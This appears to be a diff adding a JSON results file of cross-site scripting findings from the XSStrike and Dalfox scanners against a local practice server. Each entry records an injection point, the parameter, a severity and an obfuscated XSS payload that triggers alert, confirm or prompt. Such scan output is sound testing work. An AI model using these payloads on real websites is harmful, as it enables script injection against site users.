@@ -1,0 +1,366 @@
+[
+  {
+    "injection_point": "http://127.0.0.1:7000/xss/reflect/js6_sq",
+    "base_url": "http://127.0.0.1:7000/xss/reflect/js6_sq",
+    "path": "/xss/reflect/js6_sq",
+    "parameter": "in",
+    "best_payload": "<a/+/OnMoUSeovEr%0d=%0d(prompt)``>v3dm0s",
+    "severity": "Unknown",
+    "type": "",
+    "confidence": 10,
+    "source": "XSStrike",
+    "evidence": "",
+    "cwe": "",
+    "method": "GET",
+    "total_payloads": 1,
+    "sources": [
+      "XSStrike"
+    ],
+    "score": 25,
+    "all_payloads": [
+      "<a/+/OnMoUSeovEr%0d=%0d(prompt)``>v3dm0s"
+    ]
+  },
+  {
+    "injection_point": "http://127.0.0.1:7000/xss/reflect/doubq1?in=",
+    "base_url": "http://127.0.0.1:7000/xss/reflect/doubq1",
+    "path": "/xss/reflect/doubq1",
+    "parameter": "in",
+    "best_payload": "'\"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f",
+    "severity": "High",
+    "type": "V",
+    "confidence": 0,
+    "source": "Dalfox",
+    "evidence": "",
+    "cwe": "CWE-79",
+    "method": "GET",
+    "total_payloads": 2,
+    "sources": [
+      "Dalfox",
+      "XSStrike"
+    ],
+    "score": 165,
+    "all_payloads": [
+      "'\"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f",
+      "<d3v%0dONMousEOVer%09=%09confirm()%0dx>v3dm0s"
+    ]
+  },
+  {
+    "injection_point": "http://127.0.0.1:7000/xss/reflect/textarea2",
+    "base_url": "http://127.0.0.1:7000/xss/reflect/textarea2",
+    "path": "/xss/reflect/textarea2",
+    "parameter": "in",
+    "best_payload": "<d3V%09oNMOUsEOver%0d=%0dconfirm()>v3dm0s",
+    "severity": "Unknown",
+    "type": "",
+    "confidence": 10,
+    "source": "XSStrike",
+    "evidence": "",
+    "cwe": "",
+    "method": "GET",
+    "total_payloads": 1,
+    "sources": [
+      "XSStrike"
+    ],
+    "score": 45,
+    "all_payloads": [
+      "<d3V%09oNMOUsEOver%0d=%0dconfirm()>v3dm0s"
+    ]
+  },
+  {
+    "injection_point": "http://127.0.0.1:7000/xss/reflect/enc2",
+    "base_url": "http://127.0.0.1:7000/xss/reflect/enc2",
+    "path": "/xss/reflect/enc2",
+    "parameter": "in",
+    "best_payload": "\\\";confirm()//",
+    "severity": "Unknown",
+    "type": "",
+    "confidence": 6,
+    "source": "XSStrike",
+    "evidence": "",
+    "cwe": "",
+    "method": "GET",
+    "total_payloads": 1,
+    "sources": [
+      "XSStrike"
+    ],
+    "score": 41,
+    "all_payloads": [
+      "\\\";confirm()//"
+    ]
+  },
+  {
+    "injection_point": "http://127.0.0.1:7000/xss/reflect/onmouseover?in=",
+    "base_url": "http://127.0.0.1:7000/xss/reflect/onmouseover",
+    "path": "/xss/reflect/onmouseover",
+    "parameter": "in",
+    "best_payload": "'\"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f",
+    "severity": "High",
+    "type": "V",
+    "confidence": 0,
+    "source": "Dalfox",
+    "evidence": "7 line:  put value=\"changeme4'\"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#",
+    "cwe": "CWE-79",
+    "method": "GET",
+    "total_payloads": 5,
+    "sources": [
+      "Dalfox",
+      "XSStrike"
+    ],
+    "score": 165,
+    "all_payloads": [
+      "'\"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f",
+      "\">asd",
+      "'>asd",
+      "'\"><svg/onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f",
+      "\"><a%0aonmouSeOVer+=+(confirm)()>v3dm0s"
+    ]
+  },
+  {
+    "injection_point": "http://127.0.0.1:7000/xss/reflect/js_script_close",
+    "base_url": "http://127.0.0.1:7000/xss/reflect/js_script_close",
+    "path": "/xss/reflect/js_script_close",
+    "parameter": "in",
+    "best_payload": "<d3v%0doNMOUSEoVeR%0a=%0aconfirm()%0dx>v3dm0s",
+    "severity": "Unknown",
+    "type": "",
+    "confidence": 10,
+    "source": "XSStrike",
+    "evidence": "",
+    "cwe": "",
+    "method": "GET",
+    "total_payloads": 1,
+    "sources": [
+      "XSStrike"
+    ],
+    "score": 45,
+    "all_payloads": [
+      "<d3v%0doNMOUSEoVeR%0a=%0aconfirm()%0dx>v3dm0s"
+    ]
+  },
+  {
+    "injection_point": "http://127.0.0.1:7000/xss/reflect/textarea1",
+    "base_url": "http://127.0.0.1:7000/xss/reflect/textarea1",
+    "path": "/xss/reflect/textarea1",
+    "parameter": "in",
+    "best_payload": "<HTMl%0doNPOintEREnTeR+=+confirm()%0dx>",
+    "severity": "Unknown",
+    "type": "",
+    "confidence": 10,
+    "source": "XSStrike",
+    "evidence": "",
+    "cwe": "",
+    "method": "GET",
+    "total_payloads": 1,
+    "sources": [
+      "XSStrike"
+    ],
+    "score": 45,
+    "all_payloads": [
+      "<HTMl%0doNPOintEREnTeR+=+confirm()%0dx>"
+    ]
+  },
+  {
+    "injection_point": "http://127.0.0.1:7000/xss/reflect/js3_notags",
+    "base_url": "http://127.0.0.1:7000/xss/reflect/js3_notags",
+    "path": "/xss/reflect/js3_notags",
+    "parameter": "in",
+    "best_payload": "<dETailS%09oNtogGLe+=+(confirm)()>",
+    "severity": "Unknown",
+    "type": "",
+    "confidence": 10,
+    "source": "XSStrike",
+    "evidence": "",
+    "cwe": "",
+    "method": "GET",
+    "total_payloads": 1,
+    "sources": [
+      "XSStrike"
+    ],
+    "score": 25,
+    "all_payloads": [
+      "<dETailS%09oNtogGLe+=+(confirm)()>"
+    ]
+  },
+  {
+    "injection_point": "http://127.0.0.1:7000/xss/reflect/basic_in_tag",
+    "base_url": "http://127.0.0.1:7000/xss/reflect/basic_in_tag",
+    "path": "/xss/reflect/basic_in_tag",
+    "parameter": "in",
+    "best_payload": "<D3v%0aONmOUseOVER%0a=%0aconfirm()>v3dm0s",
+    "severity": "Unknown",
+    "type": "",
+    "confidence": 10,
+    "source": "XSStrike",
+    "evidence": "",
+    "cwe": "",
+    "method": "GET",
+    "total_payloads": 1,
+    "sources": [
+      "XSStrike"
+    ],
+    "score": 45,
+    "all_payloads": [
+      "<D3v%0aONmOUseOVER%0a=%0aconfirm()>v3dm0s"
+    ]
+  },
+  {
+    "injection_point": "http://127.0.0.1:7000/xss/reflect/raw1",
+    "base_url": "http://127.0.0.1:7000/xss/reflect/raw1",
+    "path": "/xss/reflect/raw1",
+    "parameter": "in",
+    "best_payload": "<D3v%09OnpOinTerENtEr%0d=%0dconfirm()%0dx//v3dm0s",
+    "severity": "Unknown",
+    "type": "",
+    "confidence": 10,
+    "source": "XSStrike",
+    "evidence": "",
+    "cwe": "",
+    "method": "GET",
+    "total_payloads": 1,
+    "sources": [
+      "XSStrike"
+    ],
+    "score": 45,
+    "all_payloads": [
+      "<D3v%09OnpOinTerENtEr%0d=%0dconfirm()%0dx//v3dm0s"
+    ]
+  },
+  {
+    "injection_point": "http://127.0.0.1:7000/xss/reflect/onmouseover_unquoted?in=",
+    "base_url": "http://127.0.0.1:7000/xss/reflect/onmouseover_unquoted",
+    "path": "/xss/reflect/onmouseover_unquoted",
+    "parameter": "in",
+    "best_payload": "'\"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f",
+    "severity": "High",
+    "type": "V",
+    "confidence": 0,
+    "source": "Dalfox",
+    "evidence": "",
+    "cwe": "CWE-79",
+    "method": "GET",
+    "total_payloads": 2,
+    "sources": [
+      "Dalfox",
+      "XSStrike"
+    ],
+    "score": 165,
+    "all_payloads": [
+      "'\"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f",
+      "><a/+/OnpoiNTERenter+=+[8].find(confirm)>v3dm0s"
+    ]
+  },
+  {
+    "injection_point": "http://127.0.0.1:7000/xss/reflect/js3",
+    "base_url": "http://127.0.0.1:7000/xss/reflect/js3",
+    "path": "/xss/reflect/js3",
+    "parameter": "in",
+    "best_payload": "<d3v%0doNPoINTErenter%0a=%0a(confirm)()>v3dm0s",
+    "severity": "Unknown",
+    "type": "",
+    "confidence": 10,
+    "source": "XSStrike",
+    "evidence": "",
+    "cwe": "",
+    "method": "GET",
+    "total_payloads": 1,
+    "sources": [
+      "XSStrike"
+    ],
+    "score": 25,
+    "all_payloads": [
+      "<d3v%0doNPoINTErenter%0a=%0a(confirm)()>v3dm0s"
+    ]
+  },
+  {
+    "injection_point": "http://127.0.0.1:7000/xss/reflect/js4_dq",
+    "base_url": "http://127.0.0.1:7000/xss/reflect/js4_dq",
+    "path": "/xss/reflect/js4_dq",
+    "parameter": "in",
+    "best_payload": "<A%09onpOintErenteR%09=%09(prompt)``>v3dm0s",
+    "severity": "Unknown",
+    "type": "",
+    "confidence": 10,
+    "source": "XSStrike",
+    "evidence": "",
+    "cwe": "",
+    "method": "GET",
+    "total_payloads": 1,
+    "sources": [
+      "XSStrike"
+    ],
+    "score": 25,
+    "all_payloads": [
+      "<A%09onpOintErenteR%09=%09(prompt)``>v3dm0s"
+    ]
+  },
+  {
+    "injection_point": "http://127.0.0.1:7000/xss/reflect/full1?in=",
+    "base_url": "http://127.0.0.1:7000/xss/reflect/full1",
+    "path": "/xss/reflect/full1",
+    "parameter": "in",
+    "best_payload": "'><sVg/onload=alert(1) id=dalfox>",
+    "severity": "High",
+    "type": "V",
+    "confidence": 0,
+    "source": "Dalfox",
+    "evidence": "6 line:  &quot; is: change_me'><sVg/onload=alert(1) id=dalfox>",
+    "cwe": "CWE-79",
+    "method": "GET",
+    "total_payloads": 2,
+    "sources": [
+      "Dalfox",
+      "XSStrike"
+    ],
+    "score": 190,
+    "all_payloads": [
+      "'><sVg/onload=alert(1) id=dalfox>",
+      "<D3V%0aOnMoUsEovER%0a=%0aconfirm()>v3dm0s"
+    ]
+  },
+  {
+    "injection_point": "http://127.0.0.1:7000/xss/dom/domwrite?in=",
+    "base_url": "http://127.0.0.1:7000/xss/dom/domwrite",
+    "path": "/xss/dom/domwrite",
+    "parameter": "",
+    "best_payload": "",
+    "severity": "High",
+    "type": "V",
+    "confidence": 0,
+    "source": "Dalfox",
+    "evidence": "",
+    "cwe": "CWE-79",
+    "method": "GET",
+    "total_payloads": 2,
+    "sources": [
+      "Dalfox"
+    ],
+    "score": 160,
+    "all_payloads": [
+      "",
+      ""
+    ]
+  },
+  {
+    "injection_point": "http://127.0.0.1:7000/xss/reflect/basic?in=",
+    "base_url": "http://127.0.0.1:7000/xss/reflect/basic",
+    "path": "/xss/reflect/basic",
+    "parameter": "in",
+    "best_payload": "'\"><img/src/onerror=.1|alert`` class=dalfox>",
+    "severity": "High",
+    "type": "V",
+    "confidence": 0,
+    "source": "Dalfox",
+    "evidence": "1 line:  2change'\"><img/src/onerror=.1|alert`` class=dalfox>",
+    "cwe": "CWE-79",
+    "method": "GET",
+    "total_payloads": 1,
+    "sources": [
+      "Dalfox"
+    ],
+    "score": 190,
+    "all_payloads": [
+      "'\"><img/src/onerror=.1|alert`` class=dalfox>"
+    ]
+  }
+]
